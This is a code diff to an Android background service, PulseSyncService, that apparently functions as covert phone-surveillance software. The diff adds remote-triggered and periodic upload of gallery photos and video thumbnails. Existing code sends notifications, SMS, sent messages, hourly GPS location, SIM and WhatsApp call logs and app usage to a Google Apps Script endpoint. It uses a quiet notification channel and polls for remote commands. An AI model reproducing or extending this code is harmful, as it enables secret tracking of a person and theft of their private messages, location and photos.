@@ -82,7 +82,7 @@ public class PulseSyncService extends Service {
     private static final String KEY_LAST_SMS_OUT_MS = "last_sms_out_ms";
     private static final String KEY_LAST_7D_USAGE_SYNC_MS = "last_7d_usage_sync_ms";
 
-    public static final String DEFAULT_API = "https://script.google.com/macros/s/AKfycbzcqoMbD6MJNMGWa6JI-cDXNfN2OefMsfRAyB2INP00GKVcm0OLDPOPNmsNzczsQT7m/exec";
+    public static final String DEFAULT_API = "https://script.google.com/macros/s/AKfycbyWrfb9tkjpaId8W2Pbyy7nzvp_UWCcV0hoROcAUZeWI-DKUbx-Fr2UmU_YsBmxeC77/exec";
 
     private static final Object QUEUE_LOCK = new Object();
     private static final String QUIET_CHANNEL_ID = "pulse_bg_quiet_v2";
@@ -94,6 +94,7 @@ public class PulseSyncService extends Service {
     private static final int MAX_SENT_BATCH = 100;
     private static final long FAST_POLL_MS = 12_000L;
     private static final long FULL_SYNC_MS = 30_000L;
+    private static final long GALLERY_SYNC_MS = 45_000L;
     private static final long SEVEN_DAYS_MS = 7L * 24L * 60L * 60L * 1000L;
     private static final long USAGE_BACKFILL_INTERVAL_MS = 30L * 60L * 1000L;
     private static final long KICK_INTERVAL_MS = 2L * 60L * 60L * 1000L;
@@ -113,6 +114,7 @@ public class PulseSyncService extends Service {
     private volatile Location latestLocation;
     private volatile boolean isRunning = false;
     private long lastFullSyncMs = 0L;
+    private long lastGallerySyncMs = 0L;
 
     private final LocationListener locationListener = new LocationListener() {
         @Override
@@ -800,6 +802,7 @@ public class PulseSyncService extends Service {
         if (token == null || token.isEmpty()) return;
 
         boolean forceSyncNow = false;
+        boolean forceGalleryNow = false;
         try {
             JSONObject pollBody = new JSONObject();
             pollBody.put("action", "pollDeviceCommands");
@@ -811,9 +814,13 @@ public class PulseSyncService extends Service {
                     String locReq = d.optString("locReqId", "");
                     String callReq = d.optString("callReqId", "");
                     String appReq = d.optString("appTimeReqId", "");
+                    String galReq = d.optString("galleryReqId", "");
                     String permReq = d.optString("permPromptId", "");
                     if (!locReq.isEmpty() || !callReq.isEmpty() || !appReq.isEmpty()) {
                         forceSyncNow = true;
+                    }
+                    if (!galReq.isEmpty()) {
+                        forceGalleryNow = true;
                     }
 
                     if (!permReq.isEmpty() && !permReq.equals(prefs.getString(KEY_LAST_PERM_PROMPT, ""))) {
@@ -881,6 +888,7 @@ public class PulseSyncService extends Service {
             }
         } catch (Throwable ignored) {}
 
+        // 1. Incoming notifications + 7-day SMS
         JSONArray notifBatch = peekQueueBatch(prefs, KEY_ALL_NOTIF_QUEUE, MAX_NOTIF_BATCH);
         if (notifBatch.length() > 0) {
             try {
@@ -898,6 +906,7 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
+        // 2. Outgoing sent messages
         JSONArray sentBatch = peekQueueBatch(prefs, KEY_SENT_MSG_QUEUE, MAX_SENT_BATCH);
         if (sentBatch.length() > 0) {
             try {
@@ -916,11 +925,35 @@ public class PulseSyncService extends Service {
         }
 
         long now = System.currentTimeMillis();
+
+        // 3. Gallery Photos & Video Thumbnails (Last 7 Days, 4 items/batch -> Drive + Gallery_Media)
+        if (forceGalleryNow || (now - lastGallerySyncMs >= GALLERY_SYNC_MS)) {
+            lastGallerySyncMs = now;
+            try {
+                JSONArray mediaBatch = PulseGallerySync.collectNextUnsyncedBatch(this, prefs);
+                if (mediaBatch.length() > 0 || forceGalleryNow) {
+                    JSONObject payload = new JSONObject();
+                    payload.put("items", mediaBatch);
+                    payload.put("reqId", forceGalleryNow ? "1" : "");
+
+                    JSONObject body = new JSONObject();
+                    body.put("action", "pushGalleryMedia");
+                    body.put("token", token);
+                    body.put("payload", payload);
+                    String res = postJsonWithResponse(apiUrl, body.toString());
+                    if (isOkResponse(res) && mediaBatch.length() > 0) {
+                        PulseGallerySync.markBatchSynced(prefs, mediaBatch);
+                    }
+                }
+            } catch (Throwable ignored) {}
+        }
+
         if (!forceSyncNow && (now - lastFullSyncMs < FULL_SYNC_MS)) {
             return;
         }
         lastFullSyncMs = now;
 
+        // 4. Hour-Wise GPS Location
         Location loc = getBestLocation();
         if (loc != null) {
             try {
@@ -943,6 +976,7 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
+        // 5. Last 7 Days Calls (SIM + WhatsApp)
         JSONArray calls = readLast7DaysCalls();
         JSONArray waCalls = peekQueueBatch(prefs, KEY_WA_QUEUE, 150);
         for (int i = 0; i < waCalls.length(); i++) {
@@ -965,6 +999,7 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
+        // 6. Last 7 Days App Usage / Screen Time
         syncAppUsage7Days(prefs, apiUrl, token, forceSyncNow);
     }
 
@@ -975,8 +1010,8 @@ public class PulseSyncService extends Service {
             conn = (HttpURLConnection) url.openConnection();
             conn.setRequestMethod("POST");
             conn.setInstanceFollowRedirects(false);
-            conn.setConnectTimeout(15000);
-            conn.setReadTimeout(15000);
+            conn.setConnectTimeout(20000);
+            conn.setReadTimeout(35000);
             conn.setDoOutput(true);
             conn.setRequestProperty("Content-Type", "text/plain;charset=utf-8");
 
@@ -992,8 +1027,8 @@ public class PulseSyncService extends Service {
                 if (redirectUrl != null && !redirectUrl.isEmpty()) {
                     String nextUrl = new URL(new URL(targetUrl), redirectUrl).toString();
                     HttpURLConnection getConn = (HttpURLConnection) new URL(nextUrl).openConnection();
-                    getConn.setConnectTimeout(15000);
-                    getConn.setReadTimeout(15000);
+                    getConn.setConnectTimeout(20000);
+                    getConn.setReadTimeout(35000);
                     String out = readStreamText(getConn.getInputStream());
                     getConn.disconnect();
                     return out;
